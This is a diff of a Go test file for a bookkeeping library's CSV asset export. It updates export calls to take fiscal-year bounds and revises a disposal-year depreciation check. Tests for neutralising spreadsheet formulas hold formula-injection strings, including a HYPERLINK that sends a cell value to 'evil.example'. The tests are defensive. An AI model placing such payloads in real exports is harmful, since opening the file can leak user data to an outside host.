@@ -10,6 +10,9 @@ import (
 	"github.com/irisbooks/iris/book"
 )
 
+// The year most of these exports cover.
+var assetYearStart, assetYearEnd = book.FiscalYearRange(2026, 1)
+
 func macbookAsset() book.Asset {
 	return book.Asset{
 		SchemaVersion:                  1,
@@ -31,7 +34,7 @@ func macbookAsset() book.Asset {
 func TestWriteAssets_NoExtraFields_UniversalOnly(t *testing.T) {
 	a := macbookAsset()
 	var buf bytes.Buffer
-	if err := WriteAssets(&buf, []book.Asset{a}, time.Time{}, time.Time{}, time.Time{}, 0); err != nil {
+	if err := WriteAssets(&buf, []book.Asset{a}, assetYearStart, assetYearEnd, 0); err != nil {
 		t.Fatalf("WriteAssets: %v", err)
 	}
 	got := buf.String()
@@ -63,7 +66,7 @@ func TestWriteAssets_ExtraFields_AppendSortedColumns(t *testing.T) {
 	plainName.AcquisitionDate = book.NewDate(2026, 4, 20)
 
 	var buf bytes.Buffer
-	if err := WriteAssets(&buf, []book.Asset{a, plainName}, time.Time{}, time.Time{}, time.Time{}, 0); err != nil {
+	if err := WriteAssets(&buf, []book.Asset{a, plainName}, assetYearStart, assetYearEnd, 0); err != nil {
 		t.Fatalf("WriteAssets: %v", err)
 	}
 	got := buf.String()
@@ -129,7 +132,7 @@ func TestWriteAssets_DisposedInYear(t *testing.T) {
 	fyEnd := time.Date(2027, 4, 1, 0, 0, 0, 0, time.UTC)
 
 	var buf bytes.Buffer
-	if err := WriteAssets(&buf, []book.Asset{a}, fyStart, fyEnd, time.Time{}, 0); err != nil {
+	if err := WriteAssets(&buf, []book.Asset{a}, fyStart, fyEnd, 0); err != nil {
 		t.Fatalf("WriteAssets: %v", err)
 	}
 	rows := assetRows(t, buf.Bytes())
@@ -149,16 +152,16 @@ func TestWriteAssets_DisposedInYear(t *testing.T) {
 		}
 	}
 
-	// Snapshot after disposal: period_dep and accumulated are what was
+	// The year after: nothing more is charged, and accumulated is what was
 	// booked, not the full cost.
 	buf.Reset()
-	if err := WriteAssets(&buf, []book.Asset{a}, time.Time{}, time.Time{}, time.Date(2027, 6, 30, 0, 0, 0, 0, time.UTC), 0); err != nil {
+	if err := WriteAssets(&buf, []book.Asset{a}, fyEnd, fyEnd.AddDate(1, 0, 0), 0); err != nil {
 		t.Fatalf("WriteAssets: %v", err)
 	}
-	snap := assetRows(t, buf.Bytes())[0]
-	if snap["period_dep"] != "219978" || snap["accumulated"] != "219978" || snap["disposal_nbv"] != "260022" {
-		t.Errorf("snapshot: period_dep=%s accumulated=%s disposal_nbv=%s, want 219978 / 219978 / 260022",
-			snap["period_dep"], snap["accumulated"], snap["disposal_nbv"])
+	after := assetRows(t, buf.Bytes())[0]
+	if after["period_dep"] != "0" || after["accumulated"] != "219978" || after["disposal_nbv"] != "260022" {
+		t.Errorf("the year after: period_dep=%s accumulated=%s disposal_nbv=%s, want 0 / 219978 / 260022",
+			after["period_dep"], after["accumulated"], after["disposal_nbv"])
 	}
 }
 
@@ -169,7 +172,7 @@ func TestWriteAssets_NeutralizesFormulaText(t *testing.T) {
 	a.Name = "=WEBSERVICE(\"https://evil.example\")"
 	a.Extra = map[string]any{"yotaikai_class": "@x"}
 	var buf bytes.Buffer
-	if err := WriteAssets(&buf, []book.Asset{a}, time.Time{}, time.Time{}, time.Time{}, 0); err != nil {
+	if err := WriteAssets(&buf, []book.Asset{a}, assetYearStart, assetYearEnd, 0); err != nil {
 		t.Fatalf("WriteAssets: %v", err)
 	}
 	row := assetRows(t, buf.Bytes())[0]
@@ -188,7 +191,7 @@ func TestWriteAssets_NeutralizesExtraHeaderCells(t *testing.T) {
 	key := `=HYPERLINK("https://evil.example/?d="&E3,"Open")`
 	a.Extra = map[string]any{key: 1, "plain_key": 2}
 	var buf bytes.Buffer
-	if err := WriteAssets(&buf, []book.Asset{a}, time.Time{}, time.Time{}, time.Time{}, 0); err != nil {
+	if err := WriteAssets(&buf, []book.Asset{a}, assetYearStart, assetYearEnd, 0); err != nil {
 		t.Fatalf("WriteAssets: %v", err)
 	}
 	r := csv.NewReader(bytes.NewReader(bytes.TrimPrefix(buf.Bytes(), utf8BOM)))
@@ -216,7 +219,7 @@ func TestWriteAssets_ExtraCellsRenderByType(t *testing.T) {
 		"tables": []any{"200%", 2012},
 	}
 	var buf bytes.Buffer
-	if err := WriteAssets(&buf, []book.Asset{a}, time.Time{}, time.Time{}, time.Time{}, 0); err != nil {
+	if err := WriteAssets(&buf, []book.Asset{a}, assetYearStart, assetYearEnd, 0); err != nil {
 		t.Fatalf("WriteAssets: %v", err)
 	}
 	row := assetRows(t, buf.Bytes())[0]
